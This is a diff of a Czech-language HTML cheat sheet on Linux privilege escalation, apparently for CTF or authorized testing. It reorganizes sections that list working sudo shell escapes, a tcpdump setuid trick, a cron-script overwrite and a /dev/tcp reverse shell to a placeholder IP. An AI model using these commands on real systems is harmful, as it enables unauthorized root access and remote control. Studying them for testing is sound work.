@@ -64,7 +64,7 @@
             font-size: 0.9em;
         }
 
-        details[open] summary::before {
+        details[open] > summary::before {
             content: '[-]';
         }
 
@@ -142,50 +142,70 @@
         </details>
 
         <details>
-            <summary>2. Privilege Escalation - Sudo</summary>
+            <summary>2. Privilege Escalation</summary>
             <div class="content">
-                <p><strong>Průzkum:</strong> <code>sudo -l</code> (hledej NOPASSWD).</p>
+                <details>
+                <summary>Sudo</summary>
+                <div class="content">
+                    <p><strong>Průzkum:</strong> <code>sudo -l</code> (hledej NOPASSWD).</p>
                 
-                <h3>Rychlé exploity</h3>
-                <ul>
-                    <li><strong>Vim:</strong> <code>sudo vim -c ':!/bin/sh'</code></li>
-                    <li><strong>Less/More/Man:</strong> <code>sudo less /etc/passwd</code> -> uvnitř napiš <code>!sh</code></li>
-                    <li><strong>Find:</strong> <code>sudo find . -exec /bin/sh \; -quit</code></li>
-                    <li><strong>Awk:</strong> <code>sudo awk 'BEGIN {system("/bin/sh")}'</code></li>
-                    <li><strong>Python:</strong> <code>sudo python3 -c 'import os; os.system("/bin/sh")'</code></li>
-                </ul>
+                    <h3>Rychlé exploity</h3>
+                    <ul>
+                        <li><strong>Vim:</strong> <code>sudo vim -c ':!/bin/sh'</code></li>
+                        <li><strong>Less/More/Man:</strong> <code>sudo less /etc/passwd</code> -> uvnitř napiš <code>!sh</code></li>
+                        <li><strong>Find:</strong> <code>sudo find . -exec /bin/sh \; -quit</code></li>
+                        <li><strong>Awk:</strong> <code>sudo awk 'BEGIN {system("/bin/sh")}'</code></li>
+                        <li><strong>Python:</strong> <code>sudo python3 -c 'import os; os.system("/bin/sh")'</code></li>
+                    </ul>
 
-                <h3>Složitější (Tcpdump)</h3>
-                <pre><code>echo 'cp /bin/sh /tmp/sh; chmod +s /tmp/sh' > /tmp/exploit
+                    <h3>Složitější (Tcpdump)</h3>
+                    <pre><code>echo 'cp /bin/sh /tmp/sh; chmod +s /tmp/sh' > /tmp/exploit
 sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/exploit -Z root
 /tmp/sh -p</code></pre>
-            </div>
-        </details>
+                </div>
+            </details>
 
-        <details>
-            <summary>3. Privilege Escalation - SUID</summary>
-            <div class="content">
-                <h3>Hledání SUID souborů</h3>
-                <pre><code>find / -perm -4000 -type f 2>/dev/null</code></pre>
-                <p><strong>Zneužití:</strong> Pokud najdeš program (např. <code>find</code>, <code>nmap</code>), jdi na GTFOBins -> SUID.</p>
-                <p>Příklad pro find: <code>./find . -exec /bin/sh -p \; -quit</code> (Všimni si <code>-p</code>).</p>
-            </div>
-        </details>
+            <details>
+                <summary>SUID</summary>
+                <div class="content">
+                    <h3>Hledání SUID souborů</h3>
+                    <pre><code>find / -perm -4000 -type f 2>/dev/null</code></pre>
+                    <p><strong>Zneužití:</strong> Pokud najdeš program (např. <code>find</code>, <code>nmap</code>), jdi na GTFOBins -> SUID.</p>
+                    <p>Příklad pro find: <code>./find . -exec /bin/sh -p \; -quit</code> (Všimni si <code>-p</code>).</p>
+                </div>
+            </details>
 
-        <details>
-            <summary>4. Privilege Escalation - Cron</summary>
-            <div class="content">
-                <h3>Hledání zranitelností</h3>
-                <pre><code>cat /etc/crontab
+            <details>
+                <summary>Cron</summary>
+                <div class="content">
+                    <h3>Hledání zranitelností</h3>
+                    <pre><code>cat /etc/crontab
 ls -la /etc/cron.*</code></pre>
-                <p><strong>Zneužití:</strong> Pokud najdeš skript, který root pravidelně spouští a ty do něj máš právo zápisu, přepiš ho:</p>
-                <pre><code>echo "cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash" > /cesta/k/skriptu.sh</code></pre>
-                <p>Počkej minutu, až to cron spustí, a pak napiš: <code>/tmp/rootbash -p</code></p>
+                    <p><strong>Zneužití:</strong> Pokud najdeš skript, který root pravidelně spouští a ty do něj máš právo zápisu, přepiš ho:</p>
+                    <pre><code>echo "cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash" > /cesta/k/skriptu.sh</code></pre>
+                    <p>Počkej minutu, až to cron spustí, a pak napiš: <code>/tmp/rootbash -p</code></p>
+                </div>
+            </details>
+
+            <details>
+                <summary>Reverse Shell</summary>
+                <div class="content">
+                    <p>Použij pouze v CTF nebo na systému, kde máš povolení k testování. Tento postup funguje, pokud <code>sudo -l</code> dovoluje spustit <code>/bin/bash</code> jako root.</p>
+                    <h3>1. Na svém stroji spusť posluchač</h3>
+                    <pre><code>nc -lvnp 4444</code></pre>
+                    <h3>2. Na cílovém stroji spusť shell přes sudo</h3>
+                    <pre><code>sudo /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/TVOJE_IP/4444 0&gt;&amp;1'</code></pre>
+                    <p>Nahraď <code>TVOJE_IP</code> adresou, na kterou se cílový stroj může připojit. Pokud je vyžadováno heslo, <code>sudo</code> si o něj řekne.</p>
+                    <h3>3. Ověř oprávnění</h3>
+                    <pre><code>id</code></pre>
+                </div>
+            </details>
+
             </div>
         </details>
 
         <details>
-            <summary>5. Reverse Shell</summary>
+            <summary>3. Reverse Shell</summary>
             <div class="content">
                 <h3>Krok 1: Posluchač</h3>
                 <pre><code>nc -lvnp 4444</code></pre>
@@ -203,21 +223,7 @@ ls -la /etc/cron.*</code></pre>
         </details>
 
         <details>
-            <summary>6. Privilege Escalation - Reverse Shell</summary>
-            <div class="content">
-                <p>Použij pouze v CTF nebo na systému, kde máš povolení k testování. Tento postup funguje, pokud <code>sudo -l</code> dovoluje spustit <code>/bin/bash</code> jako root.</p>
-                <h3>1. Na svém stroji spusť posluchač</h3>
-                <pre><code>nc -lvnp 4444</code></pre>
-                <h3>2. Na cílovém stroji spusť shell přes sudo</h3>
-                <pre><code>sudo /bin/bash -c 'bash -i &gt;&amp; /dev/tcp/TVOJE_IP/4444 0&gt;&amp;1'</code></pre>
-                <p>Nahraď <code>TVOJE_IP</code> adresou, na kterou se cílový stroj může připojit. Pokud je vyžadováno heslo, <code>sudo</code> si o něj řekne.</p>
-                <h3>3. Ověř oprávnění</h3>
-                <pre><code>id</code></pre>
-            </div>
-        </details>
-
-        <details>
-            <summary>7. Tipy a triky</summary>
+            <summary>4. Tipy a triky</summary>
             <div class="content">
                 <h3>URL Encoding</h3>
                 <ul>
